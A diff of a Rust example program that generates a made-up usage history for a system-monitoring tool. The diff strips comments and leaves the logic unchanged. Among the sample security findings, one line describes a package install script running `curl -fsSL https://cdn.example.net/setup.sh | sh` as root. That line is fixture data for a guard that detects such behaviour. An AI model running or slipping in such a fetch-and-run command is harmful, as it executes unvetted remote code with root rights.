@@ -1,6 +1,3 @@
-//! Writes a made-up history of almost three years, to try the interface with:
-//! `cargo run --release --example history -- target/made-up && RASD_DIR=$PWD/target/made-up cargo run --release`
-
 use rasd::codec;
 use rasd::net::counters::{Peer, Talk};
 use rasd::net::log;
@@ -10,14 +7,12 @@ use std::collections::BTreeMap;
 use std::io::{Error, ErrorKind};
 use std::path::PathBuf;
 
-/// The same made-up number between 0 and 1 for the same input.
 fn chance(a: i64, b: i64) -> f64 {
     let mut h = (a as u64 ^ 0x9e37_79b9_7f4a_7c15).wrapping_mul(0xff51_afd7_ed55_8ccd) ^ b as u64;
     h = (h ^ h >> 33).wrapping_mul(0xc4ce_b9fe_1a85_ec53);
     ((h ^ h >> 33) >> 11) as f64 / (1u64 << 53) as f64
 }
 
-/// Like [`chance`], but from one second or minute to the next it moves only a little.
 fn drift(ts: i64, step: i64, b: i64) -> f64 {
     if step == 3600 {
         return chance(ts, b);
@@ -28,7 +23,6 @@ fn drift(ts: i64, step: i64, b: i64) -> f64 {
     0.2 + 0.6 * slow + 0.12 * chance(ts, b)
 }
 
-/// How busy the computer is at work and in the evening.
 fn moods(ts: i64) -> (f64, f64) {
     let t = time::local(ts);
     let near = |hour: f64, width: f64| (-((t.hour as f64 - hour) / width).powi(2)).exp();
@@ -44,7 +38,6 @@ fn row(ts: i64, step: i64) -> Option<Row> {
         return None;
     }
     let (work, evening) = moods(ts);
-    // Name, percent of a thread, MiB, KiB/s on disk and on the network, and when it is used.
     let apps = [
         ("cargo", 430.0, 2400.0, 700.0, 8.0, work),
         ("brave", 55.0, 2600.0, 40.0, 110.0, work * 0.6 + evening),
@@ -72,7 +65,6 @@ fn row(ts: i64, step: i64) -> Option<Row> {
         (cols[CPU], cols[CPU_PEAK]) = (cpu, (cpu + (cpu as f64 * chance(ts, 40 + i as i64)) as u64).min(115_000));
         (cols[MEM], cols[MEM_PEAK], cols[READ], cols[WRITE]) = (mem, mem + mem / 9, disk / 3, disk);
         (0..APP_COLS).for_each(|c| sys[c] += cols[c]);
-        // As if counting network use per app had been turned on in the middle of the history.
         if network > 0.0 && ts > time::now() - 400 * 86_400 {
             cols[NET_RX] = (network * 1024.0 * level * step as f64) as u64;
             cols[NET_TX] = cols[NET_RX] / 9;
@@ -83,7 +75,6 @@ fn row(ts: i64, step: i64) -> Option<Row> {
     (sys[CPUS], sys[MEM_TOTAL]) = (12, 32 << 20);
     (sys[CPU], sys[CPU_PEAK]) = (sys[CPU].min(118_000), sys[CPU_PEAK].min(120_000));
     sys[MEM] = (sys[MEM] + (2 << 20)).min(31 << 20);
-    // The apps' own use, and at least what fits the time of day.
     let apps = sys[NET_RX];
     sys[NET_RX] = apps.max(((work + 2.0 * evening) * 130_000.0 * drift(ts, step, 7) * step as f64) as u64);
     sys[NET_TX] = sys[NET_RX] / 9;
@@ -102,8 +93,6 @@ fn main() -> Result<(), Error> {
     }
     let now = time::now();
     let hour = now - now.rem_euclid(3600);
-    // A tier's folder, seconds per row, where it starts and ends, and how much of the date names
-    // a file.
     for (tier, step, from, to, name) in [
         ("hours", 3600, hour - 25_300 * 3600, hour, 7),
         ("minutes", 60, hour, now - 60, 10),
@@ -137,12 +126,10 @@ fn main() -> Result<(), Error> {
     Ok(())
 }
 
-/// The first of the addresses of an app.
 fn seat(app: &str) -> u8 {
     app.bytes().fold(0, |n, b| (n + b % 40) % 40) * 6
 }
 
-/// Splits what an app sent and received over some addresses that are set aside for examples.
 fn talks((app, cols): &(App, [u64; APP_COLS])) -> Vec<Talk> {
     let part = |i: u8| Talk {
         app: app.clone(),
@@ -152,7 +139,6 @@ fn talks((app, cols): &(App, [u64; APP_COLS])) -> Vec<Talk> {
     if cols[NET_RX] == 0 { Vec::new() } else { (0..6).map(part).collect() }
 }
 
-/// What the addresses in [`talks`] were looked up by.
 fn names() -> String {
     let of = [
         ("cargo", ["static.crates.io", "index.crates.io", "github.com", "codeload.github.com"]),
@@ -164,7 +150,6 @@ fn names() -> String {
     of.iter().flat_map(|(app, names)| names.iter().enumerate().map(move |(i, n)| line(app, i, n))).collect()
 }
 
-/// Some of what the guard can find, in its own words.
 fn findings(now: i64) -> String {
     [
         (260, "Installs", "nordic-cursors-git: its install script, which pacman runs as root, runs `curl -fsSL https://cdn.example.net/setup.sh | sh`"),
@@ -182,7 +167,6 @@ fn findings(now: i64) -> String {
     .collect()
 }
 
-/// `2026-12-24T15` in UTC.
 fn utc(ts: i64) -> String {
     let days = ts.div_euclid(86_400) + 719_468;
     let era = days.div_euclid(146_097);
